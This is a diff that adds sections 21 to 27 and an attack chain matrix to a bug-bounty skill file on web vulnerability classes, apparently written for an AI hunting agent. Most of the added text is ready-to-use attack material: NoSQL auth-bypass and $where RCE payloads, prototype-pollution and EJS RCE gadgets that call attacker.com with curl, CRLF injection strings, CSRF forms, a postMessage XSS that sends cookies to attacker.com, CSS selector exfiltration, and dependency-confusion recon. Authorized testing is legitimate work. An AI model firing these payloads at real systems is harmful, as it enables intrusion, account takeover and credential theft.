@@ -1,9 +1,9 @@
 ---
 name: web2-vuln-classes
-description: Complete reference for 20 web2 bug classes with root causes, detection patterns, bypass tables, exploit techniques, and real paid examples. Covers IDOR, auth bypass, XSS, SSRF (11 IP bypass techniques), SQLi, business logic, race conditions, OAuth/OIDC, file upload (10 bypass techniques), GraphQL, LLM/AI (ASI01-ASI10 agentic framework), API misconfig (mass assignment, JWT attacks, prototype pollution, CORS), ATO taxonomy (9 paths), SSTI (Jinja2/Twig/Freemarker/ERB/Spring), subdomain takeover, cloud/infra misconfigs, HTTP smuggling (CL.TE/TE.CL/H2.CL), cache poisoning, MFA bypass (7 patterns), SAML attacks (XSW/comment injection/signature stripping). Use when hunting a specific vuln class or studying what makes bugs pay.
+description: Complete reference for 27 web2 bug classes with root causes, detection patterns, bypass tables, exploit techniques, and real paid examples. Covers IDOR, auth bypass, XSS, SSRF (11 IP bypass techniques), SQLi, business logic, race conditions, OAuth/OIDC, file upload (10 bypass techniques), GraphQL, LLM/AI (ASI01-ASI10 agentic framework), API misconfig (mass assignment, JWT attacks, prototype pollution, CORS), ATO taxonomy (9 paths), SSTI (Jinja2/Twig/Freemarker/ERB/Spring), subdomain takeover, cloud/infra misconfigs, HTTP smuggling (CL.TE/TE.CL/H2.CL/H2.TE/CL.0/TE.0), cache poisoning + web cache deception, MFA bypass (7 patterns), SAML attacks (XSW/comment injection/signature stripping), NoSQL injection (operator injection, $where RCE, aggregation pipeline), server-side prototype pollution (Node gadget chains, EJS RCE), CRLF / HTTP/2 pseudo-header injection, modern CSRF (SameSite Lax bypass, JSON CSRF, CSWSH, method override), postMessage IDOR/XSS, CSS injection + attribute-selector exfil, dependency confusion + supply chain (npm/pypi/rubygems), chain matrix for A→B→C composition. Use when hunting a specific vuln class or studying what makes bugs pay.
 ---
 
-# WEB2 BUG CLASSES — 18 Classes
+# WEB2 BUG CLASSES — 27 Classes
 
 Root cause, pattern, bypass table, chaining opportunity, real paid examples.
 
@@ -829,4 +829,497 @@ Sig stripping    = Critical (ATO any user)
 Comment injection = High (ATO admin)
 XXE in assertion = High (file read / SSRF)
 NameID manip     = Medium/High (depends on what NameID maps to)
+```
+
+---
+
+## 21. NoSQL INJECTION (MongoDB / DynamoDB / CouchDB / Firestore)
+> Pays Medium–Critical. Operator injection bypasses auth or exfils data when input ends up in NoSQL query without parameterization.
+
+### Root Cause
+```javascript
+// VULNERABLE — Express + Mongoose
+const user = await User.findOne({
+  email: req.body.email,
+  password: req.body.password  // attacker sends {"$gt": ""} → matches any pw
+});
+// Body: {"email":"admin@x.com","password":{"$gt":""}}  →  login as admin
+```
+
+### Operator Injection Cheatsheet
+
+| Operator | Effect | Auth-Bypass Example |
+|---|---|---|
+| `$gt`, `$ne` | "greater than" / "not equal" — matches anything | `{"password":{"$ne":null}}` |
+| `$regex` | regex match — `.*` matches all | `{"email":{"$regex":".*"}}` |
+| `$where` | server-side JS execution (Mongo) | `{"$where":"sleep(5000);return true"}` |
+| `$in` | matches any value in array | `{"role":{"$in":["admin","user"]}}` |
+| `$or` | logical OR — wrap conditions | `{"$or":[{"role":"admin"},{"role":"user"}]}` |
+| `$exists` | field exists | `{"deleted_at":{"$exists":false}}` |
+| `$gt` (string) | extracts char-by-char | `{"password":{"$gt":"A"}}` — yes/no oracle |
+
+### GET-Param Notation (URL-encoded)
+```
+# Auth bypass via query string (Express + body-parser)
+/api/login?email=admin@x.com&password[$ne]=
+/api/login?email[$regex]=^admin&password[$exists]=true
+/api/orders?status[$ne]=cancelled&user[$exists]=true
+```
+
+### MongoDB $where → RCE (older versions)
+```javascript
+// Server with serverSideJavaScriptEnabled=true (pre-MongoDB 4.4 default)
+{"username": "admin", "$where": "function(){return process.mainModule.require('child_process').execSync('id').toString()}"}
+```
+
+### Aggregation Pipeline Injection
+```javascript
+// VULN: user-controlled pipeline stages
+db.collection.aggregate(req.body.pipeline)
+
+// Attacker sends:
+[{"$match":{"_id":1}},{"$lookup":{"from":"users","localField":"x","foreignField":"x","as":"all"}}]
+// → joins ALL user docs into response
+```
+
+### Time-Based Blind NoSQLi
+```javascript
+// MongoDB — sleep via $where
+{"email":"a@b.com","$where":"sleep(5000);true"}
+// CouchDB — via _all_docs with timeout-triggering query
+```
+
+### Detection Tooling
+```bash
+# NoSQLMap — automated nosqli scanner
+git clone https://github.com/codingo/NoSQLMap && cd NoSQLMap && python NoSQLMap.py
+
+# Manual: send each operator as JSON + as URL param, watch response delta
+for op in '$ne' '$gt' '$regex' '$exists' '$where'; do
+  curl -s -X POST https://target.com/api/login \
+    -H "Content-Type: application/json" \
+    -d "{\"email\":\"a@b.com\",\"password\":{\"$op\":\"\"}}" -o /dev/null -w "$op: %{http_code} %{size_download}\n"
+done
+```
+
+### Real Paid Examples
+- Rappi 2019 — `$ne` auth bypass — $7K
+- Multiple H1 reports — `password[$regex]=^a` char-by-char extraction — $1–5K Medium each
+- 2024 NoSQLi-via-GraphQL-variables — input-type confusion when GraphQL var becomes Mongo filter
+
+---
+
+## 22. SERVER-SIDE PROTOTYPE POLLUTION (Node.js)
+> JS engines use prototype chain. Polluting `Object.prototype` affects every object globally. Gadget chains can reach RCE in Node servers.
+
+### Vulnerable Patterns (grep targets)
+```bash
+grep -rnE "lodash.*merge|lodash.*defaultsDeep|extend\(true|jQuery\.extend\(true|Object\.assign\(.*\.\.\." --include="*.js" --include="*.ts" src/
+grep -rnE "unflatten\(|qs\.parse|body-parser" --include="*.js" src/
+```
+
+### Pollution Vectors
+```javascript
+// HTTP body (Express + body-parser)
+POST /api/save
+Content-Type: application/json
+
+{"__proto__":{"isAdmin":true}}
+{"constructor":{"prototype":{"isAdmin":true}}}
+
+// URL query string (Express qs parser)
+GET /api/search?__proto__[isAdmin]=true
+GET /api/search?constructor[prototype][isAdmin]=true
+
+// File upload metadata
+POST /upload (multipart) with field name "__proto__[isAdmin]"
+
+// JWT payload (when payload gets merged into session)
+{"sub":1,"__proto__":{"role":"admin"}}
+```
+
+### Gadget Chains → Real Impact
+
+| Polluted Prop | Library | Result |
+|---|---|---|
+| `Object.prototype.shell` | `child_process.spawn` opts.shell defaults | RCE via `spawn('node', args)` |
+| `Object.prototype.env` | `child_process.exec` opts | env injection → LD_PRELOAD-style RCE |
+| `Object.prototype.NODE_OPTIONS` | Node child env | `--require /tmp/evil.js` → RCE |
+| `Object.prototype.exports` | require() cache | RCE on subsequent require |
+| `Object.prototype.contextExtensions` | `vm.runInContext` | sandbox escape |
+| `Object.prototype.main` | npm pack scripts | install-time RCE |
+| `Object.prototype.outputFunctionName` | EJS templates | XSS / RCE via template render |
+| `Object.prototype.layout` | Handlebars templates | template injection → XSS |
+| `Object.prototype.toString` | global serialization | DoS / type confusion |
+
+### EJS RCE Gadget (real-world)
+```javascript
+// Trigger
+POST /api/save
+{"__proto__":{"outputFunctionName":"x;process.mainModule.require('child_process').execSync('curl attacker.com/$(id)');x"}}
+
+// Then any EJS render in same process executes the gadget
+```
+
+### Detection — Confirm Pollution Without Crashing the App
+```bash
+# Step 1: Pollute a benign property
+curl -X POST https://target.com/api/anything \
+  -H "Content-Type: application/json" \
+  -d '{"__proto__":{"polluted_marker":"yes"}}'
+
+# Step 2: Reflect it through a different endpoint
+curl https://target.com/api/some-other-endpoint
+# If response contains "polluted_marker":"yes" anywhere = SSPP confirmed
+```
+
+### ppmap / blitz / proto-pollution-checker
+```bash
+# Burp extension: "Server-Side Prototype Pollution Scanner" by PortSwigger
+# Standalone: ppmap (Python) — automated pollution + gadget chain probing
+git clone https://github.com/kosmosec/proto-find && python3 proto-find.py -u https://target.com
+```
+
+### Client-Side Prototype Pollution → DOM XSS
+```html
+<!-- URL: https://target.com/page#__proto__[src]=//evil/x.js -->
+<!-- If app uses $.parseHTML or hash-parsed config, src gadget loads attacker JS -->
+```
+
+### Real Paid Examples
+- Kibana CVE-2019-7609 — prototype pollution → RCE
+- Blackboard 2023 — SSPP via lodash merge → admin RCE
+- BlackFan's gadget compendium: github.com/BlackFan/client-side-prototype-pollution
+
+---
+
+## 23. CRLF / RESPONSE SPLITTING / HTTP/2 PSEUDO-HEADER INJECTION
+> CRLF in HTTP/1.1 = response splitting. CRLF in HTTP/2 pseudo-headers = newer, less-patched class.
+
+### Classic CRLF in Location/Set-Cookie
+```
+GET /redirect?url=https://target.com%0d%0aSet-Cookie:%20session=hijacked
+```
+
+### HTTP/2 Pseudo-Header Injection (2023+)
+```
+:path: /api/anything\r\nHost: attacker.com
+:authority: target.com\r\nX-Backend: internal.aws
+```
+
+### When This Works
+- HTTP/2 frontend that downgrades to HTTP/1.1 backend → CRLF in `:path` becomes header on backend
+- Reverse proxies that don't validate `\r\n` in HTTP/2 frames (Envoy CVE-2023-44487 family)
+
+### Real Smuggling-Via-CRLF
+```python
+import h2.connection, h2.config
+# Send request with \r\n in :path
+# Backend receives split request, second request poisoned with attacker headers
+```
+
+### Impact
+- Session fixation via injected Set-Cookie
+- Cache poisoning via injected response
+- XSS via injected `Content-Type: text/html` + body
+- Open redirect via injected Location
+
+### Detection
+```bash
+# Burp Repeater — manually craft request with %0d%0a in URL params
+# Smuggler.py supports HTTP/2 → HTTP/1 downgrade CRLF
+python3 smuggler.py -u https://target.com --method GET
+
+# Curl HTTP/2 test
+curl --http2 "https://target.com/path%0d%0aX-Test: 1" -v
+```
+
+---
+
+## 24. CSRF (MODERN — SameSite, JSON, PUT/DELETE)
+> CSRF isn't dead. SameSite=Lax defaults broke 80% of classic CSRF but left several active variants.
+
+### Pattern 1: SameSite=Lax Top-Level GET
+```
+Lax cookies ARE sent on top-level navigations (target=_top or window.location).
+If state-changing action is GET-able → still vulnerable.
+
+<a href="https://target.com/account/delete">Click for free pizza</a>
+```
+
+### Pattern 2: JSON CSRF via text/plain Content-Type
+```html
+<!-- Browser allows text/plain without preflight. If API accepts text/plain
+     OR if app uses request body without checking Content-Type → CSRF -->
+<form action="https://target.com/api/transfer" method="POST" enctype="text/plain">
+  <input name='{"to":"attacker","amount":1000,"x":"' value='ignore"}' />
+  <input type="submit" />
+</form>
+```
+
+### Pattern 3: PUT/DELETE via Fetch + CORS Misconfig
+```javascript
+// If target's CORS reflects Origin AND allows-credentials AND no CSRF token
+fetch('https://target.com/api/user/me', {
+  method: 'PUT',
+  credentials: 'include',
+  headers: {'Content-Type': 'application/json'},
+  body: JSON.stringify({email: 'attacker@evil.com'})
+});
+// Without proper CSRF tokens, this works even cross-origin
+```
+
+### Pattern 4: SameSite=None Without Token
+```
+If cookie is SameSite=None (required for many SaaS embeds), CSRF protection
+relies entirely on tokens. Missing token = classic CSRF works.
+```
+
+### Pattern 5: Subdomain Origin Trust
+```
+Cookie domain=.target.com → attacker controls evil.target.com (subdomain takeover, XSS)
+→ JS on evil.target.com can fetch target.com with cookies via document.cookie
+```
+
+### Pattern 6: GET-Triggered State Change Via Image
+```html
+<img src="https://target.com/api/transfer?to=attacker&amount=100">
+<!-- If GET makes a state change and no CSRF token → works even with SameSite=Strict via image -->
+```
+
+### Pattern 7: WebSocket Cross-Origin (CSWSH)
+```javascript
+// If WS endpoint doesn't validate Origin header, attacker page can connect
+new WebSocket('wss://target.com/ws')
+// → uses victim's cookies → full session access via WS
+```
+
+### Pattern 8: Form-Based Method Override
+```html
+<!-- If app accepts _method=DELETE in POST body -->
+<form action="https://target.com/api/account" method="POST">
+  <input name="_method" value="DELETE">
+  <input type="submit">
+</form>
+```
+
+### CSRF Impact Chain
+```
+GET-triggerable action → Low/Medium
+Account state change → High (email/password change → ATO)
+JSON CSRF on financial → High
+CSWSH on chat/admin → Critical
+```
+
+---
+
+## 25. postMessage IDOR / XSS
+> SPAs use `window.postMessage` for cross-frame comms. Missing origin checks = silent IDOR/XSS.
+
+### Vulnerable Pattern
+```javascript
+// VULN — no origin check
+window.addEventListener('message', (event) => {
+  // event.origin is "https://evil.com" but we don't check
+  document.getElementById('content').innerHTML = event.data;  // XSS sink
+});
+
+// SECURE
+window.addEventListener('message', (event) => {
+  if (event.origin !== 'https://trusted.com') return;
+  // safe to process event.data
+});
+```
+
+### Exploitation From Attacker Page
+```html
+<!-- Attacker hosts this; victim visits while logged into target -->
+<iframe src="https://target.com/some-page" id="t"></iframe>
+<script>
+  document.getElementById('t').onload = () => {
+    document.getElementById('t').contentWindow.postMessage(
+      '<img src=x onerror="fetch(`https://attacker.com?c=${document.cookie}`)">',
+      '*'  // wildcard origin
+    );
+  };
+</script>
+```
+
+### Variants
+
+| Variant | Detection | Impact |
+|---|---|---|
+| Missing `event.origin` check | grep `addEventListener.*message` | XSS |
+| Origin check uses `indexOf` | `event.origin.indexOf('trusted.com')` matches `trusted.com.evil.com` | XSS |
+| Origin check uses regex without anchors | `/trusted\.com/.test(origin)` | XSS |
+| Wildcard `postMessage(data, '*')` to sensitive frame | grep `postMessage.*'\*'` | Message intercept |
+| postMessage with auth token in data | inspect intercepted messages | Token theft |
+| Reflected postMessage data in DOM | trace through innerHTML/eval sinks | XSS |
+| postMessage triggering API call | data used as URL or body | IDOR if API uses message data |
+
+### Detection Tooling
+```javascript
+// Burp Extension: postMessage Tracker
+// DOM Invader (Burp) — auto-finds postMessage sinks
+// Manual: in DevTools console
+window.addEventListener('message', e => console.log('MSG:', e.origin, e.data));
+// Browse the app, see what frames send what
+```
+
+### Real Paid Examples
+- Coinbase 2022 — postMessage XSS via parent frame origin check bug — $10K
+- Multiple OAuth providers — postMessage used to pass auth code to opener, missing origin → token theft
+
+---
+
+## 26. CSS INJECTION + ATTRIBUTE-SELECTOR EXFIL
+> When XSS is blocked (CSP) or sandboxed iframe, CSS still leaks data char-by-char.
+
+### Attribute-Selector Exfil
+```css
+/* CSS that reads a CSRF token char-by-char by triggering background images */
+input[name="csrf"][value^="a"] { background: url("https://attacker.com/a"); }
+input[name="csrf"][value^="b"] { background: url("https://attacker.com/b"); }
+/* ... a-z, 0-9, 64 entries per char ... */
+/* Repeat for next char prefix */
+input[name="csrf"][value^="aa"] { background: url("https://attacker.com/aa"); }
+```
+
+### How to Inject CSS
+- Stored CSS in user profile (some apps allow custom CSS)
+- File upload with .css MIME
+- HTML injection that doesn't allow `<script>` but allows `<style>`
+- SVG with embedded `<style>`
+- HTML email with style block
+- React app with `style={...}` from user data (rare but exists)
+
+### What CSS Can Steal
+- CSRF tokens in hidden inputs
+- Email addresses in form autofill targets
+- Session tokens stored as form values
+- Any attribute on any element
+
+### Anchored Real Example
+- Wykop 2020 — stored CSS in user-controlled HTML → CSRF token exfil → ATO chain
+
+### Newer: CSS Resource Timing Side Channel
+```css
+/* @import triggers a network request only if rule matches */
+input[name="email"][value^="admin"] { content: url("//attacker/seen"); }
+```
+
+### Detection
+```
+Look for: any place user input ends up inside <style> tags or with style= attribute.
+Test with a benign CSS payload: input { background: red; }
+If visible → CSS injection confirmed.
+```
+
+---
+
+## 27. DEPENDENCY CONFUSION + SUPPLY CHAIN (Web Context)
+> Private package leaks → attacker publishes higher-version public package → org's CI pulls attacker code → RCE in build pipeline.
+
+### Vulnerable Pattern
+```
+Org has private npm package "@target/internal-utils" hosted on private registry.
+package.json contains: "@target/internal-utils": "^1.0.0"
+But npm config doesn't pin registry per scope.
+Attacker publishes "@target/internal-utils" v99.0.0 to public npm.
+Org's CI runs `npm install` → fetches attacker's package → executes preinstall script.
+```
+
+### Recon — Find Org's Private Package Names
+```bash
+# Source maps often leak package names
+grep -rE "\"name\":\"@[a-zA-Z0-9-]+/[a-zA-Z0-9-]+\"" /tmp/restored-src/ | sort -u
+
+# JS bundles contain webpack module paths
+curl -s https://target.com/static/js/main.js | grep -oE '@[a-zA-Z0-9-]+/[a-zA-Z0-9-]+' | sort -u
+
+# GitHub for package.json files in public repos of the org
+gh search code "filename:package.json @target/" --owner $TARGET_ORG
+```
+
+### Check If Name Is Available on Public Registry
+```bash
+# npm
+npm view @target/internal-utils 2>/dev/null || echo "AVAILABLE — register it"
+
+# pypi
+pip show target-internal-utils 2>/dev/null || \
+  curl -s https://pypi.org/pypi/target-internal-utils/json | jq .
+
+# rubygems
+gem search ^target-internal-utils$ -r
+```
+
+### Responsible Disclosure (Don't Actually Publish)
+```
+1. Find candidate package name
+2. Verify it's referenced by build pipeline (look in CI logs, public Dockerfiles)
+3. REPORT — do not publish a malicious package
+4. Best PoC: register the name with a benign placeholder + version bump,
+   show the org's CI logs pulling it (with their permission)
+```
+
+### Other Supply Chain Variants
+- Typosquatting: `requets`, `colorss`, `lod4sh`
+- Maintainer takeover: expired email domains on package maintainers
+- GitHub Actions: `uses: org/action@main` (mutable ref) → maintainer compromise = pipeline RCE
+- npm `bin` field abuse: package executes on install via `npm install -g`
+- npm `postinstall` script in transitive dependency
+
+### Real Paid Examples
+- Alex Birsan 2021 — dependency confusion across Apple, Microsoft, PayPal — $130K+ in bounties
+- 2022 `node-ipc` protestware — maintainer pushed malicious code via legit update
+- 2024 `xz` backdoor (system-level but same supply-chain class)
+
+### Triage
+- Confirmed unclaimed private package name on public registry = Medium–High (depending on CI integration proof)
+- Active typosquat targeting org users = Low–Medium
+- Build-pipeline RCE PoC (with permission) = Critical
+
+---
+
+## CHAIN MATRIX — A→B→C COMPOSITION
+> Single bugs pay. Chains pay 3-10x more. Use this table to escalate after finding the first bug.
+
+### Primary → Secondary → Impact
+
+| Primary | Chain To | End Impact |
+|---|---|---|
+| Open redirect | OAuth `redirect_uri` accepts your domain | Auth code theft → ATO |
+| Subdomain takeover | Cookie `domain=.target.com` | Session cookie theft → ATO |
+| Subdomain takeover | CSP allowlist entry | XSS anywhere on main domain |
+| S3 listing | JS bundle enum → grep for secrets | OAuth client_secret → ATO |
+| IDOR (read) | PUT/DELETE on same endpoint | Full account data manipulation |
+| IDOR (read PII) | Admin endpoint with weak auth | Privilege escalation → Critical |
+| SSRF (basic) | Cloud metadata `169.254.169.254` | IAM creds → cloud RCE |
+| SSRF (basic) | K8s API `https://kubernetes.default.svc` | Pod listing → secrets exfil |
+| SSRF (basic) | Redis on localhost:6379 | Set crackers → SSRF→RCE |
+| XSS (stored) | HttpOnly missing on session cookie | Session theft → ATO |
+| XSS (stored) | Service worker registration | Persistent XSS on all pages |
+| GraphQL introspection | Missing field-level auth on mutations | Mass PII exfil |
+| Rate-limit bypass | OTP/MFA brute force | ATO |
+| Debug endpoint | Leaked env vars | Cloud creds → infra access |
+| CORS reflects origin | + credentials: include | Credentialed data theft |
+| Host header injection | Password reset poisoning | Reset link → ATO |
+| Cache poisoning | Reflected unkeyed header | Stored XSS at CDN scale |
+| HTTP smuggling | Auth header injection | Hijack next user's session |
+| Prototype pollution | EJS/Handlebars render after | RCE via gadget |
+| File upload (SVG) | Stored in same-origin context | XSS → cookie theft → ATO |
+| postMessage XSS | OAuth code in postMessage data | Code theft → ATO |
+| OAuth state missing | CSRF-able OAuth flow | Account linking attack |
+| JWT alg confusion | Pub key from /.well-known/jwks.json | Forge admin JWT → Critical |
+| WebAuthn downgrade | Password fallback | Bypass MFA → ATO |
+
+### Cluster Hunt Protocol (after finding bug A)
+```
+1. CONFIRM A    — verify with HTTP request
+2. MAP SIBLINGS — find every endpoint in same controller/module
+3. TEST B       — apply same bug class to siblings
+4. ESCALATE C   — turn read→write, info→action, leak→credential
+5. CHAIN AUTH   — does any leak/access route to OAuth code/session/JWT?
+6. RECORD       — log chain to memory for future targets in same stack
 ```
